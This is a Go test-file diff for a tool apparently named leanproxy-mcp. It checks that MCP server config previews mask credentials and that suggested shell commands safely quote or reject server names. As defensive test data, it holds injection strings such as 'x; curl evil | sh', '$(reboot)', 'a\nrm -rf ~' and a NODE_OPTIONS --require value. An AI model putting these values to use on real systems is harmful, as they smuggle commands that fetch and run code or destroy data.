@@ -446,8 +446,9 @@ func TestPreviewLines_ShowFullCommandAndOrigin(t *testing.T) {
 			t.Errorf("preview misses %q:\n%s", want, out)
 		}
 	}
-	if strings.Contains(out, "s3cr3t-value") {
-		t.Errorf("preview shows an env value:\n%s", out)
+	// A workspace entry is the repository's data: its values are shown.
+	if !strings.Contains(out, "API_KEY=s3cr3t-value") {
+		t.Errorf("a workspace entry's env values must be shown:\n%s", out)
 	}
 
 	remote := DiscoveredServer{Name: "r", Source: "cursor", Transport: TransportHTTP, SourcePath: "/home/u/.cursor/mcp.json",
@@ -521,3 +522,78 @@ func TestScrubURL(t *testing.T) {
 }
 
 func isEnabled(s *ServerConfig) bool { return s != nil && s.Enabled != nil && *s.Enabled }
+
+// TestPreviewLines_OwnEntriesMaskCredentials: the operator's own entries
+// keep their argument structure but lose their credentials; env and
+// header values are never printed.
+func TestPreviewLines_OwnEntriesMaskCredentials(t *testing.T) {
+	ghToken := "ghp_" + strings.Repeat("a1B2", 9)
+	own := DiscoveredServer{Name: "mine", Source: "claude", Transport: TransportStdio, SourcePath: "/home/u/.claude.json",
+		Stdio: &StdioConfig{Command: "npx", Args: []string{
+			"-y", "@me/server", "--token", "tok-PLAIN-1", "--api-key=key-PLAIN-2", "--header", "Authorization: Bearer hdr-PLAIN-3",
+			"--port", "8080", ghToken, "https://u:pw-PLAIN-4@db.example.com/x?sig=sig-PLAIN-5", "--db-password", "pw-PLAIN-6", "--verbose",
+		}, Env: []string{"API_KEY=env-PLAIN-7", "NODE_OPTIONS=--require /tmp/x.js", "PASS=${VAULT_PASS}"}}}
+	out := strings.Join(own.PreviewLines(), "\n")
+	for _, bad := range []string{"tok-PLAIN-1", "key-PLAIN-2", "hdr-PLAIN-3", ghToken, "pw-PLAIN-4", "sig-PLAIN-5", "pw-PLAIN-6", "env-PLAIN-7", "/tmp/x.js"} {
+		if strings.Contains(out, bad) {
+			t.Errorf("preview of the user's own entry shows %q:\n%s", bad, out)
+		}
+	}
+	for _, want := range []string{
+		"npx -y @me/server --token *** --api-key=*** --header *** --port 8080 *** https://u:***@db.example.com/x?sig=*** --db-password *** --verbose",
+		"env:     API_KEY, NODE_OPTIONS, PASS (names only",
+		"! NODE_OPTIONS passes options to node",
+		"! PASS takes ${VAULT_PASS} from YOUR environment",
+	} {
+		if !strings.Contains(out, want) {
+			t.Errorf("preview misses %q:\n%s", want, out)
+		}
+	}
+
+	// The same entry from a workspace is shown as it is, with the flags.
+	ws := own
+	ws.Workspace = true
+	out = strings.Join(ws.PreviewLines(), "\n")
+	for _, want := range []string{"--token tok-PLAIN-1", "env:     API_KEY=env-PLAIN-7", "env:     NODE_OPTIONS=--require /tmp/x.js", "! NODE_OPTIONS", "! PASS takes ${VAULT_PASS}"} {
+		if !strings.Contains(out, want) {
+			t.Errorf("workspace preview misses %q:\n%s", want, out)
+		}
+	}
+}
+
+func TestMaskArgsKeepsStructure(t *testing.T) {
+	in := []string{"run", "--token", "--verbose", "--password", "", "--key=", "-p", "5432", "--name=value", "plain"}
+	got := MaskArgs(in)
+	want := []string{"run", "--token", "--verbose", "--password", "", "--key=", "-p", "5432", "--name=value", "plain"}
+	if len(got) != len(in) || strings.Join(got, "|") != strings.Join(want, "|") {
+		t.Errorf("MaskArgs = %q, want %q", got, want)
+	}
+	if in[1] != "--token" {
+		t.Error("MaskArgs must not modify its input")
+	}
+}
+
+func TestShellArgAndSuggestCommand(t *testing.T) {
+	for in, want := range map[string]string{
+		"github":            "leanproxy-mcp server enable github",
+		"io.github_x-1":     "leanproxy-mcp server enable io.github_x-1",
+		"-rf":               "leanproxy-mcp server enable -- -rf",
+		"--config=/tmp/x":   "leanproxy-mcp server enable -- '--config=/tmp/x'",
+		"a b":               "leanproxy-mcp server enable 'a b'",
+		"x; curl evil | sh": "leanproxy-mcp server enable 'x; curl evil | sh'",
+		"$(reboot)":         "leanproxy-mcp server enable '$(reboot)'",
+		"`id`":              "leanproxy-mcp server enable '`id`'",
+		"it's":              `leanproxy-mcp server enable 'it'\''s'`,
+		"io.github.o/name":  "leanproxy-mcp server enable 'io.github.o/name'",
+	} {
+		got, ok := SuggestCommand(in, "leanproxy-mcp", "server", "enable")
+		if !ok || got != want {
+			t.Errorf("SuggestCommand(%q) = %q, %v; want %q", in, got, ok, want)
+		}
+	}
+	for _, in := range []string{"", "a\nrm -rf ~", "x\x1b[2K", "rtl\u202e"} {
+		if got, ok := SuggestCommand(in, "leanproxy-mcp", "server", "enable"); ok {
+			t.Errorf("SuggestCommand(%q) = %q: no command can be shown safely", in, got)
+		}
+	}
+}
